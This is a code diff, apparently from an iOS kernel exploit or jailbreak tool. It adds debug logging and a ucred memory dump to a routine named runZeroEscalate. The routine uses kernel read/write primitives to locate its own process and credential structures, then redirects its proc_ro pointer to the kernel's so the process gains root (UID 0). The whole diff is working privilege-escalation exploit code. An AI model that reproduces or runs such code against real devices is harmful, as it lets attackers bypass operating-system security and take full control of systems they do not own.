@@ -1469,9 +1469,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
 - (int)runZeroEscalate
 {
+    fprintf(stderr, "ESCALATE: begin\n");
     KRWInfo info = krw_info();
+    fprintf(stderr, "ESCALATE: base=%llx slide=%llx caps=%llx\n",
+        (unsigned long long)info.kernelBase,
+        (unsigned long long)info.kernelSlide,
+        (unsigned long long)info.capabilities);
     int status = krw_kread_bulk_session_begin();
+    fprintf(stderr, "ESCALATE: bulk_session_begin status=%d\n", status);
     if (status != KRWStatusOK) {
+        fprintf(stderr, "ESCALATE: FAIL bulk session begin: %s\n",
+            [krw_last_error() UTF8String]);
         [self append:[NSString stringWithFormat:
             @"ZERO bulk session begin failed: %@", krw_last_error()]];
         return status;
@@ -1480,6 +1488,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint64_t kernelMagic = 0;
     int magicStatus = krw_kreadbuf(info.kernelBase, &kernelMagic,
                                     sizeof(kernelMagic));
+    fprintf(stderr, "ESCALATE: magic=%08x status=%d\n",
+        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus);
     [self append:[NSString stringWithFormat:
         @"ZERO guard magic=0x%08x status=%d",
         (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus]];
@@ -1497,6 +1507,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p
                                     thread:&thread tro:&tro
                                credential:&credential];
+    fprintf(stderr, "ESCALATE: chain ok=%d proc=%llx uid=%u\n",
+        resolved, (unsigned long long)p, currentUID);
     [self append:[NSString stringWithFormat:
         @"ZERO chain ok=%d P=%#llx uid=%u", resolved, p, currentUID]];
 
@@ -1504,9 +1516,31 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if (p) {
         krw_kreadbuf(p + 0x18, &myProcRo, sizeof(myProcRo));
     }
+    fprintf(stderr, "ESCALATE: myProc=%llx myProcRo=%llx\n",
+        (unsigned long long)p, (unsigned long long)myProcRo);
+
+    // Also dump the ucred for analysis
+    uint64_t myUcred = 0;
+    if (myProcRo) {
+        krw_kreadbuf(myProcRo + 0x30, &myUcred, sizeof(myUcred));
+    }
+    fprintf(stderr, "ESCALATE: myUcred=%llx\n", (unsigned long long)myUcred);
+    if (myUcred) {
+        uint8_t ucredDump[0x60];
+        memset(ucredDump, 0, sizeof(ucredDump));
+        krw_kreadbuf(myUcred, ucredDump, sizeof(ucredDump));
+        fprintf(stderr, "ESCALATE: ucred dump (0x60 bytes):\n");
+        for (int i = 0; i < 0x60; i += 8) {
+            uint64_t val = 0;
+            memcpy(&val, ucredDump + i, 8);
+            fprintf(stderr, "  +%02x: %016llx\n", i, (unsigned long long)val);
+        }
+    }
+
     [self append:[NSString stringWithFormat:
-        @"ZERO my_proc=%#llx my_proc_ro=%#llx", p, myProcRo]];
+        @"ZERO my_proc=%#llx my_proc_ro=%#llx my_ucred=%#llx", p, myProcRo, myUcred]];
     if (!p || ![self chainLooksLikeKernelPointer:myProcRo]) {
+        fprintf(stderr, "ESCALATE: FAIL cannot resolve own proc/proc_ro\n");
         [self append:@"ZERO aborted: cannot resolve own proc/proc_ro"];
         krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
@@ -1552,10 +1586,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if ([self chainLooksLikeKernelPointer:kernelCredPtr]) {
         krw_kreadbuf(kernelCredPtr + 0x18, &kernelUID, sizeof(kernelUID));
     }
+    fprintf(stderr, "ESCALATE: kernelProcRo=%llx kernelCred=%llx kernelUID=%u\n",
+        (unsigned long long)kernelProcRo, (unsigned long long)kernelCredPtr, kernelUID);
     [self append:[NSString stringWithFormat:
         @"ZERO target_proc_ro=%#llx target_cred=%#llx target_uid=%u",
         kernelProcRo, kernelCredPtr, kernelUID]];
     if (kernelUID != 0) {
+        fprintf(stderr, "ESCALATE: FAIL target uid is not 0\n");
         [self append:@"ZERO aborted: target proc_ro does not have UID 0"];
         krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
@@ -1566,13 +1603,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // --- Write kernel's proc_ro to our proc+0x18 ---
     // The proc is in GEN3 (writable zone), not in the RO zone.
     // The type-9 exact write targets a writable page, so it should succeed.
+    fprintf(stderr, "ESCALATE: WRITE proc+0x18 (%llx): %llx -> %llx route=exact-type9\n",
+        (unsigned long long)(p + 0x18),
+        (unsigned long long)myProcRo, (unsigned long long)kernelProcRo);
     [self append:[NSString stringWithFormat:
         @"ZERO REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=exact-type9",
         p, myProcRo, kernelProcRo]];
     int writeStatus = krw_kwrite64_exact(p + 0x18, kernelProcRo);
+    fprintf(stderr, "ESCALATE: WRITE status=%d\n", writeStatus);
     [self append:[NSString stringWithFormat:
         @"ZERO REDIRECT status=%d", writeStatus]];
     if (writeStatus != KRWStatusOK) {
+        fprintf(stderr, "ESCALATE: WRITE FAIL: %s\n", [krw_last_error() UTF8String]);
         [self append:[NSString stringWithFormat:
             @"ZERO REDIRECT failed: %@", krw_last_error()]];
         return KRWStatusVerificationFailed;
@@ -1581,6 +1623,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t newUID = (uint32_t)getuid();
     uint32_t newEUID = (uint32_t)geteuid();
     uint32_t newGID = (uint32_t)getgid();
+    fprintf(stderr, "ESCALATE: RESULT uid=%u euid=%u gid=%u root=%d\n",
+        newUID, newEUID, newGID, newUID == 0 ? 1 : 0);
     [self append:[NSString stringWithFormat:
         @"ZERO uid=%u euid=%u gid=%u", newUID, newEUID, newGID]];
 
